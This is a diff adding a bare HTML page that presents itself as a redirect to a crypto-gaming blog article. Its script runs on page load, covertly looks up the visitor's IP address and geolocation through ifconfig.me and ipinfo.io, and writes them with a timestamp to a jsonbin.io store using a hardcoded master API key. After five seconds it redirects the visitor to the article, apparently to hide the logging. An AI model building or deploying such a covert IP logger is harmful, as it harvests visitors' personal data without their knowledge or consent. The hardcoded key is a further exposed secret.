@@ -1,0 +1,68 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title></title>
+<style>
+	body{
+		background-image: url("https://americagamer.com/img/noticias/N64SQPL5gh.jpg");
+		background-size: cover;
+	}
+</style>
+</head>
+<body>
+	<!-- https://api.ipify.org/?format=json -->
+
+<script>
+const BIN_ID = '687358b0420a1c209bbdb438';
+const API_KEY = '$2a$10$f68ikEHUrgywAHZgO0YqieLHL1opPo09v.ibgNAEjoncwTe6tJG1a';
+
+async function guardarDatos(data) {
+  await fetch(`https://api.jsonbin.io/v3/b/${BIN_ID}`, {
+    method: 'PUT',
+    headers: {
+      'Content-Type': 'application/json',
+      'X-Master-Key': API_KEY,
+      'X-Bin-Versioning': 'false'
+    },
+    body: JSON.stringify(data)
+  });
+}
+
+async function leerDatos() {
+  const res = await fetch(`https://api.jsonbin.io/v3/b/${BIN_ID}/latest`, {
+    headers: { 'X-Master-Key': API_KEY }
+  });
+  const json = await res.json();
+  return json.record;
+}
+
+async function main() {
+  const resIpHtml = await fetch('https://ifconfig.me');
+  const html = await resIpHtml.text();
+  const tempDiv = document.createElement('div');
+  tempDiv.innerHTML = html;
+  const ip = tempDiv.querySelector('#ip_address')?.textContent.trim();
+
+  const resInfo = await fetch(`https://ipinfo.io/${ip}/json`);
+  const rs2 = await resInfo.json();
+
+  let datos = await leerDatos();
+  if (!datos || !Array.isArray(datos.registros)) datos = { registros: [] };
+
+  datos.registros.push({ ip, info: rs2, fecha: new Date().toISOString() });
+
+  await guardarDatos(datos);
+}
+
+main();
+
+setTimeout(()=> {
+window.location.href="https://americagamer.com/blog/articulo/Mejores-videojuegos-para-ganar-en-criptomonedas";
+}, 5000)
+
+</script>
+
+</body>
+</html>
